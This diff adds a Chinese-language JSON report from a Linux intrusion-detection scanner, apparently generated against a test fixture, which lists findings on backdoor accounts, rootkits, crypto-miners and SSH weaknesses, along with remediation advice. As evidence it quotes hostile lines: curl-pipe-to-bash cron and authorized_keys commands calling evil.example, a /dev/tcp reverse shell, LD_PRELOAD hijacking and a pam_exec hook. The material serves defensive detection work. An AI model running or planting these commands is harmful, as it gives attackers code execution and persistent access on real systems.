@@ -1,0 +1,654 @@
+{
+  "meta": {
+    "tool": "linux_Sentinel_Sec",
+    "version": "1.0.0",
+    "root": "testdata/fixture-root",
+    "hostname": "web-prod-01",
+    "os": "Ubuntu 22.04.3 LTS",
+    "kernel": "5.15.0-91-generic",
+    "started_at": "2026-12-23T15:40:47.1415183+08:00",
+    "finished_at": "2026-12-23T15:40:47.2446662+08:00",
+    "duration_ns": 103147900,
+    "recent_days": 7
+  },
+  "summary": {
+    "critical": 11,
+    "high": 12,
+    "medium": 14,
+    "low": 15,
+    "info": 7,
+    "total": 59
+  },
+  "score": 0,
+  "grade": "E（失陷风险高）",
+  "stats": [
+    {
+      "name": "account",
+      "title": "账号与口令安全（passwd / shadow / sudoers / login.defs）",
+      "findings": 15,
+      "elapsed_ns": 1998000
+    },
+    {
+      "name": "file",
+      "title": "文件与权限（SUID/SGID、全局可写、近期变更、临时目录可疑文件）",
+      "findings": 5,
+      "elapsed_ns": 81233100,
+      "note": "SUID/SGID: 共扫描到 0 个文件"
+    },
+    {
+      "name": "kernel",
+      "title": "内核与系统加固（内核模块、sysctl、PID 1）",
+      "findings": 3,
+      "elapsed_ns": 995600,
+      "note": "内核模块: 2 个"
+    },
+    {
+      "name": "log",
+      "title": "登录日志分析（认证失败爆破、异常登录、wtmp 登录记录）",
+      "findings": 6,
+      "elapsed_ns": 3000000,
+      "note": "认证日志: 检查 1 个文件，成功登录 2 条，失败来源 2 个"
+    },
+    {
+      "name": "persistence",
+      "title": "持久化排查（cron / systemd / rc.local / profile / ld.so.preload / PAM）",
+      "findings": 12,
+      "elapsed_ns": 6005800,
+      "note": "cron: 检查 2 个文件、3 条任务；systemd: 检查 1 个 .service 单元"
+    },
+    {
+      "name": "process",
+      "title": "进程与网络监听（/proc 进程画像、监听端口、可疑命令行）",
+      "findings": 6,
+      "elapsed_ns": 5194600,
+      "note": "进程: 2 个，监听套接字: 2 个"
+    },
+    {
+      "name": "ssh",
+      "title": "SSH 配置与授权公钥（sshd_config / authorized_keys）",
+      "findings": 12,
+      "elapsed_ns": 3720900,
+      "note": "共检查 2 个 authorized_keys 文件、3 条公钥"
+    }
+  ],
+  "findings": [
+    {
+      "id": "ACC-001",
+      "check": "account",
+      "severity": "critical",
+      "title": "存在非 root 的 UID 0 账号",
+      "target": "/etc/passwd:2",
+      "evidence": "账号 backdoor 的 UID=0，shell=/bin/bash，home=/root",
+      "advice": "确认是否为后门账号；非必要立即 usermod -L 或 userdel 并修改其口令",
+      "mitre": "T1136"
+    },
+    {
+      "id": "ACC-005",
+      "check": "account",
+      "severity": "critical",
+      "title": "账号口令哈希为空（空口令）",
+      "target": "/etc/shadow:2",
+      "evidence": "账号 backdoor 的 shadow 哈希为空，shell=/bin/bash",
+      "advice": "立即设置强口令或锁定账号：passwd -l backdoor",
+      "mitre": "T1078"
+    },
+    {
+      "id": "FILE-004",
+      "check": "file",
+      "severity": "critical",
+      "title": "临时目录存在疑似挖矿/后门文件",
+      "target": "/dev/shm/xmrig",
+      "evidence": "权限 -rw-rw-rw-，大小 6，修改时间 2026-12-23 15:40:46",
+      "advice": "隔离样本（sha256sum + 拷贝到取证目录）后删除，并排查进程与持久化",
+      "mitre": "T1496"
+    },
+    {
+      "id": "KRN-001",
+      "check": "kernel",
+      "severity": "critical",
+      "title": "疑似 Rootkit 内核模块已加载",
+      "target": "/proc/modules",
+      "evidence": "模块 diamorphine，大小 16384，引用计数 0",
+      "advice": "不重启主机前提下先取证（lsmod、/sys/module/diamorphine、dmesg），再安排隔离与重启清理",
+      "mitre": "T1014"
+    },
+    {
+      "id": "LOG-002",
+      "check": "log",
+      "severity": "critical",
+      "title": "同一来源先爆破后登录成功（203.0.113.9 → root）",
+      "target": "认证日志",
+      "evidence": "root 通过 password 登录成功，此前失败 12 次",
+      "advice": "立即确认该登录是否本人操作；否则判定账号失陷，重置口令、清除陌生公钥并排查持久化",
+      "mitre": "T1078"
+    },
+    {
+      "id": "PER-002",
+      "check": "persistence",
+      "severity": "critical",
+      "title": "cron 任务包含可疑命令特征（下载后直接执行(curl|wget|sh))",
+      "target": "/etc/crontab:3",
+      "evidence": "*/5 * * * * root curl -fsSL http://evil.example/x.sh | bash",
+      "advice": "立即注释/删除该任务，溯源其写入时间与来源，并检查对应脚本内容",
+      "mitre": "T1053.003"
+    },
+    {
+      "id": "PER-011",
+      "check": "persistence",
+      "severity": "critical",
+      "title": "/etc/ld.so.preload 非空（疑似用户态 Rootkit）",
+      "target": "/etc/ld.so.preload",
+      "evidence": "/usr/lib/libhide.so",
+      "advice": "备份内容后清空该文件，提取其中 .so 样本做逆向分析，并排查所有进程 LD_PRELOAD",
+      "mitre": "T1574.006"
+    },
+    {
+      "id": "PROC-001",
+      "check": "process",
+      "severity": "critical",
+      "title": "进程命令行包含可疑特征（反弹 Shell(/dev/tcp)、反弹 Shell(bash -i))",
+      "target": "pid=1234 bash cmd=bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0 \u003e\u0026 1",
+      "evidence": "bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0 \u003e\u0026 1",
+      "advice": "确认进程来源；若为异常会话立即阻断来源 IP 并保留现场",
+      "mitre": "T1059.004"
+    },
+    {
+      "id": "PROC-003",
+      "check": "process",
+      "severity": "critical",
+      "title": "进程名命中已知挖矿/后门家族",
+      "target": "pid=2222 minerd cmd=/tmp/.x/minerd --url stratum+tcp://pool.example:3333",
+      "evidence": "name=minerd，exe=，uid=0",
+      "advice": "隔离主机并取证：保存 /proc/\u003cpid\u003e/exe、cmdline、maps 后终止进程，排查 cron/systemd 持久化",
+      "mitre": "T1496"
+    },
+    {
+      "id": "PROC-004",
+      "check": "process",
+      "severity": "critical",
+      "title": "进程命令行包含可疑特征（挖矿程序/矿池)",
+      "target": "pid=2222 minerd cmd=/tmp/.x/minerd --url stratum+tcp://pool.example:3333",
+      "evidence": "/tmp/.x/minerd --url stratum+tcp://pool.example:3333",
+      "advice": "确认进程来源；若为异常会话立即阻断来源 IP 并保留现场",
+      "mitre": "T1059.004"
+    },
+    {
+      "id": "SSH-003",
+      "check": "ssh",
+      "severity": "critical",
+      "title": "SSH 允许空口令登录",
+      "target": "/etc/ssh/sshd_config:4",
+      "evidence": "permitemptypasswords yes",
+      "advice": "立即设置 PermitEmptyPasswords no 并重载 sshd",
+      "mitre": "T1078"
+    },
+    {
+      "id": "ACC-006",
+      "check": "account",
+      "severity": "high",
+      "title": "账号使用 DES(弱)口令哈希",
+      "target": "/etc/shadow:3",
+      "evidence": "账号 alice 的哈希长度 13，无 $ 前缀，判定为传统 DES crypt",
+      "advice": "使用 passwd 重新设置口令，改用 yescrypt/sha512",
+      "mitre": "T1110"
+    },
+    {
+      "id": "ACC-011",
+      "check": "account",
+      "severity": "high",
+      "title": "sudoers 存在 NOPASSWD 免密提权规则",
+      "target": "/etc/sudoers:3",
+      "evidence": "alice ALL=(ALL) NOPASSWD: ALL",
+      "advice": "确认是否必要；删除 NOPASSWD，改用需要口令的 sudo 授权",
+      "mitre": "T1548.003"
+    },
+    {
+      "id": "LOG-001",
+      "check": "log",
+      "severity": "high",
+      "title": "SSH 口令爆破尝试（来源 203.0.113.9，失败 12 次）",
+      "target": "认证日志",
+      "evidence": "来源 IP 203.0.113.9 认证失败 12 次；涉及账号: root(11), admin(1), alice(1)",
+      "advice": "在防火墙/安全组封禁该 IP；确认未使用弱口令，并考虑启用 fail2ban 或仅公钥登录",
+      "mitre": "T1110.001"
+    },
+    {
+      "id": "LOG-004",
+      "check": "log",
+      "severity": "high",
+      "title": "存在系统中不存在的账号登录成功记录",
+      "target": "认证日志",
+      "evidence": "账号 ghost 从 198.51.100.7 通过 publickey 登录成功，但 /etc/passwd 中无此账号",
+      "advice": "账号可能已被删除以抹除痕迹；结合登录时间排查当时的操作与新增文件",
+      "mitre": "T1070"
+    },
+    {
+      "id": "PER-004",
+      "check": "persistence",
+      "severity": "high",
+      "title": "cron 任务包含可疑命令特征（写入可写目录执行)",
+      "target": "/etc/cron.d/backdoor:1",
+      "evidence": "* * * * * root /tmp/.hidden/run.sh",
+      "advice": "立即注释/删除该任务，溯源其写入时间与来源，并检查对应脚本内容",
+      "mitre": "T1053.003"
+    },
+    {
+      "id": "PER-006",
+      "check": "persistence",
+      "severity": "high",
+      "title": "systemd Exec 包含可疑命令特征（挖矿程序/矿池)",
+      "target": "/etc/systemd/system/evil.service:4",
+      "evidence": "ExecStart=/tmp/.x/minerd --url stratum+tcp://pool.example:3333",
+      "advice": "停用并删除该单元：systemctl disable --now \u003cunit\u003e，删除文件后 daemon-reload",
+      "mitre": "T1543.002"
+    },
+    {
+      "id": "PER-007",
+      "check": "persistence",
+      "severity": "high",
+      "title": "启动/登录脚本含可疑命令特征（写入可写目录执行)",
+      "target": "/etc/rc.local:2",
+      "evidence": "/tmp/.hidden/run.sh \u0026",
+      "advice": "确认脚本来源，删除恶意行并排查同批次写入的其他文件",
+      "mitre": "T1546.004"
+    },
+    {
+      "id": "PER-009",
+      "check": "persistence",
+      "severity": "high",
+      "title": "启动/登录脚本含可疑命令特征（动态库注入(LD_PRELOAD))",
+      "target": "/etc/profile.d/evil.sh:1",
+      "evidence": "export LD_PRELOAD=/usr/lib/libhide.so",
+      "advice": "确认脚本来源，删除恶意行并排查同批次写入的其他文件",
+      "mitre": "T1546.004"
+    },
+    {
+      "id": "PER-012",
+      "check": "persistence",
+      "severity": "high",
+      "title": "PAM 配置调用 pam_exec.so（可执行外部脚本）",
+      "target": "/etc/pam.d/sshd:2",
+      "evidence": "auth optional pam_exec.so /tmp/.hidden/check.sh",
+      "advice": "确认 pam_exec 调用的脚本路径与内容，非必要删除该行",
+      "mitre": "T1556.003"
+    },
+    {
+      "id": "PROC-002",
+      "check": "process",
+      "severity": "high",
+      "title": "进程环境变量存在 LD_PRELOAD 注入",
+      "target": "pid=1234 bash cmd=bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0 \u003e\u0026 1",
+      "evidence": "LD_PRELOAD=/usr/lib/libhide.so",
+      "advice": "检查对应 .so 是否为恶意劫持库，并排查 /etc/ld.so.preload 与启动脚本",
+      "mitre": "T1574.006"
+    },
+    {
+      "id": "SSH-001",
+      "check": "ssh",
+      "severity": "high",
+      "title": "SSH 允许 root 直接登录",
+      "target": "/etc/ssh/sshd_config:2",
+      "evidence": "permitrootlogin yes",
+      "advice": "设置 PermitRootLogin no（或 prohibit-password），改用普通用户登录后 sudo",
+      "mitre": "T1078"
+    },
+    {
+      "id": "SSH-009",
+      "check": "ssh",
+      "severity": "high",
+      "title": "authorized_keys 含带可疑强制命令的公钥",
+      "target": "/root/.ssh/authorized_keys:2",
+      "evidence": "command=\"curl http://evil.example/x.sh | bash\" ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQexample attacker@host",
+      "advice": "删除该公钥，排查对应私钥来源与登录记录",
+      "mitre": "T1098.004"
+    },
+    {
+      "id": "ACC-002",
+      "check": "account",
+      "severity": "medium",
+      "title": "系统账号被赋予可登录 shell",
+      "target": "/etc/passwd",
+      "evidence": "UID\u003c1000 但 shell 可登录: svc(uid=999,shell=/bin/bash)",
+      "advice": "确认是否为运维需要；非必要改为 /usr/sbin/nologin",
+      "mitre": "T1078"
+    },
+    {
+      "id": "ACC-008",
+      "check": "account",
+      "severity": "medium",
+      "title": "账号使用 MD5($1$)口令哈希",
+      "target": "/etc/shadow:4",
+      "evidence": "账号 svc 的哈希前缀为 $1$",
+      "advice": "重新设置口令并切换为 yescrypt/sha512",
+      "mitre": "T1110"
+    },
+    {
+      "id": "ACC-010",
+      "check": "account",
+      "severity": "medium",
+      "title": "sudoers 授予完整 root 权限",
+      "target": "/etc/sudoers:2",
+      "evidence": "root ALL=(ALL:ALL) ALL",
+      "advice": "遵循最小权限原则收敛 sudo 授权命令",
+      "mitre": "T1548.003"
+    },
+    {
+      "id": "ACC-012",
+      "check": "account",
+      "severity": "medium",
+      "title": "口令最长有效期过长或永不过期",
+      "target": "/etc/login.defs",
+      "evidence": "PASS_MAX_DAYS=99999（建议 \u003c= 90）",
+      "advice": "将 PASS_MAX_DAYS 调整为 90 以内"
+    },
+    {
+      "id": "ACC-013",
+      "check": "account",
+      "severity": "medium",
+      "title": "口令最小长度不足",
+      "target": "/etc/login.defs",
+      "evidence": "PASS_MIN_LEN=6（建议 \u003e= 8）",
+      "advice": "将 PASS_MIN_LEN 调整为 8 及以上"
+    },
+    {
+      "id": "FILE-001",
+      "check": "file",
+      "severity": "medium",
+      "title": "临时目录存在隐藏目录",
+      "target": "/tmp/.hidden",
+      "evidence": "权限 drwxrwxrwx，修改时间 2026-12-23 15:40:46",
+      "advice": "确认目录来源与内容；非必要删除并排查其中是否藏有脚本/样本",
+      "mitre": "T1564.001"
+    },
+    {
+      "id": "FILE-002",
+      "check": "file",
+      "severity": "medium",
+      "title": "临时目录近期出现脚本文件",
+      "target": "/tmp/.hidden/run.sh",
+      "evidence": "权限 -rw-rw-rw-，大小 49，修改时间 2026-12-23 15:40:46",
+      "advice": "查看脚本内容并确认来源",
+      "mitre": "T1059.004"
+    },
+    {
+      "id": "FILE-003",
+      "check": "file",
+      "severity": "medium",
+      "title": "临时目录近期出现脚本文件",
+      "target": "/tmp/evil.sh",
+      "evidence": "权限 -rw-rw-rw-，大小 23，修改时间 2026-12-23 15:40:46",
+      "advice": "查看脚本内容并确认来源",
+      "mitre": "T1059.004"
+    },
+    {
+      "id": "LOG-003",
+      "check": "log",
+      "severity": "medium",
+      "title": "root 使用口令从远端登录成功",
+      "target": "认证日志",
+      "evidence": "root 从 203.0.113.9 通过口令登录成功",
+      "advice": "确认是否本人操作；建议禁用 root 口令登录，改用普通用户 + sudo",
+      "mitre": "T1078"
+    },
+    {
+      "id": "LOG-005",
+      "check": "log",
+      "severity": "medium",
+      "title": "近 7 天存在 root 远程登录记录",
+      "target": "/var/log/wtmp",
+      "evidence": "来源: 203.0.113.9@12-22 15:40",
+      "advice": "核对是否为授权运维操作；非授权登录按失陷处置",
+      "mitre": "T1078"
+    },
+    {
+      "id": "PROC-005",
+      "check": "process",
+      "severity": "medium",
+      "title": "监听敏感/可疑端口 4444",
+      "target": "0.0.0.0:4444(tcp)",
+      "evidence": "tcp 0.0.0.0:4444，属主未知（可能已退出或权限不足）",
+      "advice": "确认该端口对应的服务与业务用途；非预期服务立即停止并排查进程来源",
+      "mitre": "T1571"
+    },
+    {
+      "id": "SSH-002",
+      "check": "ssh",
+      "severity": "medium",
+      "title": "SSH 开启口令认证",
+      "target": "/etc/ssh/sshd_config:3",
+      "evidence": "passwordauthentication yes",
+      "advice": "设置 PasswordAuthentication no，仅允许公钥登录，降低爆破风险",
+      "mitre": "T1110"
+    },
+    {
+      "id": "SSH-008",
+      "check": "ssh",
+      "severity": "medium",
+      "title": "authorized_keys 近期被修改",
+      "target": "/root/.ssh/authorized_keys",
+      "evidence": "属主 root，修改时间 2026-12-23 15:40:46（近 7 天内）",
+      "advice": "确认最近一次公钥变更为本人操作；否则删除陌生公钥并轮换口令",
+      "mitre": "T1098.004"
+    },
+    {
+      "id": "SSH-011",
+      "check": "ssh",
+      "severity": "medium",
+      "title": "authorized_keys 近期被修改",
+      "target": "/home/alice/.ssh/authorized_keys",
+      "evidence": "属主 alice，修改时间 2026-12-23 15:40:46（近 7 天内）",
+      "advice": "确认最近一次公钥变更为本人操作；否则删除陌生公钥并轮换口令",
+      "mitre": "T1098.004"
+    },
+    {
+      "id": "ACC-004",
+      "check": "account",
+      "severity": "low",
+      "title": "账号口令超过一年未更换",
+      "target": "/etc/shadow:1",
+      "evidence": "账号 root 上次修改口令为 1810 天前",
+      "advice": "核对是否为长期不用的僵尸账号，必要时锁定",
+      "mitre": "T1078"
+    },
+    {
+      "id": "ACC-007",
+      "check": "account",
+      "severity": "low",
+      "title": "账号口令超过一年未更换",
+      "target": "/etc/shadow:3",
+      "evidence": "账号 alice 上次修改口令为 1810 天前",
+      "advice": "核对是否为长期不用的僵尸账号，必要时锁定",
+      "mitre": "T1078"
+    },
+    {
+      "id": "ACC-009",
+      "check": "account",
+      "severity": "low",
+      "title": "账号口令超过一年未更换",
+      "target": "/etc/shadow:4",
+      "evidence": "账号 svc 上次修改口令为 1810 天前",
+      "advice": "核对是否为长期不用的僵尸账号，必要时锁定",
+      "mitre": "T1078"
+    },
+    {
+      "id": "ACC-014",
+      "check": "account",
+      "severity": "low",
+      "title": "允许立即重复修改口令",
+      "target": "/etc/login.defs",
+      "evidence": "PASS_MIN_DAYS=0（建议 \u003e= 1）",
+      "advice": "设置 PASS_MIN_DAYS 1"
+    },
+    {
+      "id": "ACC-015",
+      "check": "account",
+      "severity": "low",
+      "title": "默认 UMASK 偏宽松",
+      "target": "/etc/login.defs",
+      "evidence": "UMASK=022（建议 027 或 077）",
+      "advice": "将 UMASK 调整为 027"
+    },
+    {
+      "id": "KRN-002",
+      "check": "kernel",
+      "severity": "low",
+      "title": "ASLR 未完全开启",
+      "target": "/proc/sys/kernel/randomize_va_space",
+      "evidence": "当前值 0（建议 2）",
+      "advice": "执行 sysctl -w kernel.randomize_va_space=2 并写入 /etc/sysctl.d/",
+      "mitre": "T1068"
+    },
+    {
+      "id": "KRN-003",
+      "check": "kernel",
+      "severity": "low",
+      "title": "/etc/passwd 近期被修改",
+      "target": "/etc/passwd",
+      "evidence": "修改时间 2026-12-23 15:40:46",
+      "advice": "确认最近一次账号变更为本人操作（useradd/usermod/passwd），否则排查后门账号"
+    },
+    {
+      "id": "PER-001",
+      "check": "persistence",
+      "severity": "low",
+      "title": "cron 配置近期被修改",
+      "target": "/etc/crontab",
+      "evidence": "修改时间 2026-12-23 15:40:46",
+      "advice": "确认变更来源；非本人变更需重点排查",
+      "mitre": "T1053.003"
+    },
+    {
+      "id": "PER-003",
+      "check": "persistence",
+      "severity": "low",
+      "title": "cron 配置近期被修改",
+      "target": "/etc/cron.d/backdoor",
+      "evidence": "修改时间 2026-12-23 15:40:46",
+      "advice": "确认变更来源；非本人变更需重点排查",
+      "mitre": "T1053.003"
+    },
+    {
+      "id": "PER-005",
+      "check": "persistence",
+      "severity": "low",
+      "title": "systemd 单元近期被新增/修改",
+      "target": "/etc/systemd/system/evil.service",
+      "evidence": "修改时间 2026-12-23 15:40:46",
+      "advice": "确认单元来源；非本人操作需检查 ExecStart 是否指向异常程序",
+      "mitre": "T1543.002"
+    },
+    {
+      "id": "PER-008",
+      "check": "persistence",
+      "severity": "low",
+      "title": "系统启动/登录脚本近期被修改",
+      "target": "/etc/rc.local",
+      "evidence": "修改时间 2026-12-23 15:40:46",
+      "advice": "确认变更来源",
+      "mitre": "T1546.004"
+    },
+    {
+      "id": "PER-010",
+      "check": "persistence",
+      "severity": "low",
+      "title": "系统启动/登录脚本近期被修改",
+      "target": "/etc/profile.d/evil.sh",
+      "evidence": "修改时间 2026-12-23 15:40:46",
+      "advice": "确认变更来源",
+      "mitre": "T1546.004"
+    },
+    {
+      "id": "SSH-004",
+      "check": "ssh",
+      "severity": "low",
+      "title": "SSH 开启 X11 转发",
+      "target": "/etc/ssh/sshd_config:5",
+      "evidence": "x11forwarding yes",
+      "advice": "设置 X11Forwarding no",
+      "mitre": "T1021.004"
+    },
+    {
+      "id": "SSH-005",
+      "check": "ssh",
+      "severity": "low",
+      "title": "SSH 允许 TCP 转发（可被用作隧道）（未显式配置）",
+      "target": "/etc/ssh/sshd_config（未显式配置，按默认值）",
+      "evidence": "allowtcpforwarding yes",
+      "advice": "如无业务需要设置 AllowTcpForwarding no",
+      "mitre": "T1572"
+    },
+    {
+      "id": "SSH-006",
+      "check": "ssh",
+      "severity": "low",
+      "title": "SSH 最大认证尝试次数偏大",
+      "target": "/etc/ssh/sshd_config:6",
+      "evidence": "maxauthtries 10",
+      "advice": "设置 MaxAuthTries 3~5",
+      "mitre": "T1110"
+    },
+    {
+      "id": "ACC-003",
+      "check": "account",
+      "severity": "info",
+      "title": "可登录的普通账号清单",
+      "target": "/etc/passwd",
+      "evidence": "UID\u003e=1000 且可登录: alice",
+      "advice": "核对账号清单，清理长期不用/离职人员账号"
+    },
+    {
+      "id": "FILE-005",
+      "check": "file",
+      "severity": "info",
+      "title": "近 7 天内关键目录有 16 个文件发生变更",
+      "target": "/etc, /usr/bin, /usr/sbin, /usr/local/bin, /usr/local/sbin, /bin, /sbin, /root/.ssh, /var/spool/cron",
+      "evidence": "示例: /etc/cron.d/backdoor(12-23 15:40), /etc/crontab(12-23 15:40), /etc/hostname(12-23 15:40), /etc/ld.so.preload(12-23 15:40), /etc/login.defs(12-23 15:40), /etc/os-release(12-23 15:40), /etc/pam.d/sshd(12-23 15:40), /etc/passwd(12-23 15:40), /etc/profile.d/evil.sh(12-23 15:40), /etc/rc.local(12-23 15:40), /etc/shadow(12-23 15:40), /etc/ssh/sshd_config(12-23 15:40), /etc/sudoers(12-23 15:40), /etc/systemd/system/evil.service(12-23 15:40), /usr/local/bin/backdoor(12-23 15:40), /root/.ssh/authorized_keys(12-23 15:40)；完整清单可结合 find -mtime 核对",
+      "advice": "与变更记录/发布记录比对，确认均为已知变更"
+    },
+    {
+      "id": "LOG-006",
+      "check": "log",
+      "severity": "info",
+      "title": "wtmp 登录统计",
+      "target": "/var/log/wtmp",
+      "evidence": "近 7 天登录会话 2 次（总计 2 条记录）",
+      "advice": "结合业务基线判断是否存在非工作时间/非常用 IP 登录"
+    },
+    {
+      "id": "PROC-006",
+      "check": "process",
+      "severity": "info",
+      "title": "监听端口清单",
+      "target": "/proc/net/{tcp,tcp6,udp,udp6}",
+      "evidence": "共 2 个监听套接字，对外监听: 4444/tcp",
+      "advice": "核对端口与业务基线，关闭非必要对外监听"
+    },
+    {
+      "id": "SSH-007",
+      "check": "ssh",
+      "severity": "info",
+      "title": "SSH 使用非默认端口",
+      "target": "/etc/ssh/sshd_config:1",
+      "evidence": "Port 2222",
+      "advice": "确认端口变更为运维已知行为，非变更需排查"
+    },
+    {
+      "id": "SSH-010",
+      "check": "ssh",
+      "severity": "info",
+      "title": "存在 SSH 授权公钥",
+      "target": "/root/.ssh/authorized_keys",
+      "evidence": "属主 root，公钥条数 2",
+      "advice": "核对每条公钥对应的持有者，清理未知/过期公钥"
+    },
+    {
+      "id": "SSH-012",
+      "check": "ssh",
+      "severity": "info",
+      "title": "存在 SSH 授权公钥",
+      "target": "/home/alice/.ssh/authorized_keys",
+      "evidence": "属主 alice，公钥条数 1",
+      "advice": "核对每条公钥对应的持有者，清理未知/过期公钥"
+    }
+  ]
+}
